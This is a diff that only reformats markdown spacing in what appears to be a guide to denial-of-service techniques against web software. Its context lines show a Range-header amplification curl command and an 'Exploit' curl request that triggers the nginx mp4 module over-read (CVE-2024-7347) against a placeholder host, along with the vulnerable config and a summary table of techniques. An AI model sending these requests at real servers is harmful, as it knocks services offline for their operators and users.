@@ -101,6 +101,7 @@ curl -s -o /dev/null -w "%{size_download}" -H "Range: bytes=0-,0-,0-,0-,0-,0-,0-
 nginx's `ngx_http_mp4_module` parses MP4 container metadata before streaming for `start=` time-offset requests. Malformed MP4 with manipulated atom size/offset causes buffer over-read, corrupting memory and crashing worker. Repeated requests exhaust worker pool.
 
 Preconditions:
+
 1. nginx compiled with `ngx_http_mp4_module`
 2. `mp4` directive in `location` block
 3. Attacker can supply MP4 files nginx will process
@@ -116,6 +117,7 @@ grep -r "mp4;" /etc/nginx/
 ```
 
 **Vulnerable config:**
+
 ```nginx
 location /video/ {
     mp4;
@@ -125,6 +127,7 @@ location /video/ {
 ```
 
 **Exploit:**
+
 ```bash
 # start= triggers mp4 module atom parsing
 curl -s "https://target.example.com/video/malformed.mp4?start=0" > /dev/null
@@ -223,7 +226,7 @@ define('WP_ALLOW_REPAIR', true);
 ## Key Takeaways
 
 | Technique | Auth Required | Single Request? | Impact Layer |
-|-----------|---------------|-----------------|--------------|
+| ----------- | --------------- | ----------------- | -------------- |
 | GraphQL circular introspection depth amplification | No | Yes | CPU / memory |
 | HTTP Range header response amplification (CVE-2024-26141) | No | Yes | Bandwidth / memory |
 | nginx mp4 module buffer over-read worker crash (CVE-2024-7347) | No | Yes | Process availability |
